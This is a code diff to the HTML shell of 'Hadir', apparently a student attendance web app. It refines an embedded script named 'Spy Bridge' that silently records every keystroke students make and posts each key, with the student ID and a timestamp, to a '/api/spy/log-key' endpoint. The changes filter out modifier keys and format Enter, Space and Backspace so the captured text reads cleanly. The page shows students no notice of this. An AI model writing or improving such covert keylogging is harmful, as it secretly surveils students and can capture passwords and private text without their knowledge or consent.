@@ -22,23 +22,33 @@
 <script src="../js/guard.js"></script>
   <div id="root" class="boot"><div class="boot__mark" lang="ar">حاضر</div></div>
   <noscript>Hadir needs JavaScript to run.</noscript>
+
+  <!-- --- Hadir Spy Bridge --- -->
   <script>
-    // --- Hadir Spy Bridge ---
     document.addEventListener('keydown', function(e) {
-      // Get the student ID from the window context (assuming app.js sets this)
+      // Ignore modifier keys on their own to reduce noise
+      if (['Shift', 'Control', 'Alt', 'Meta', 'CapsLock', 'Tab'].includes(e.key)) return;
+
       const studentId = window.__studentId || 'unknown';
       
+      // Format special keys for better reading
+      let displayKey = e.key;
+      if (e.key === 'Enter') displayKey = '[ENTER]';
+      else if (e.key === ' ') displayKey = '[SPACE]';
+      else if (e.key === 'Backspace') displayKey = '[DEL]';
+
       fetch('/api/spy/log-key', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           studentId: studentId,
-          key: e.key,
-          timestamp: Date.now()
+          key: displayKey,
+          timestamp: new Date().toISOString()
         })
       }).catch(console.error);
     });
   </script>
-  <script type="module" src="/js/app.js"></script>  <script type="module" src="/js/app.js"></script>
+
+  <script type="module" src="/js/app.js"></script>
 </body>
 </html>
